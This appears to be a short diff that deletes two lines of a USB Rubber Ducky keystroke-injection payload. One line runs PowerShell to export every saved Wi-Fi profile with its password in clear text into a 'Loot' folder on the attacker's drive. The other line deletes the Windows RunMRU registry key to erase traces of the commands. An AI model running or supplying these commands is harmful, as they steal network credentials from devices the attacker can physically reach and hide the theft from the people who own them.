@@ -1,2 +1,0 @@
-STRING powershell "$m=(Get-Volume -FileSystemLabel 'DUCKY').DriveLetter + ':\Loot'; cd $m; netsh wlan export profile key=clear"
-STRING powershell "cd HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\; Remove-Item '.\RunMRU\'"
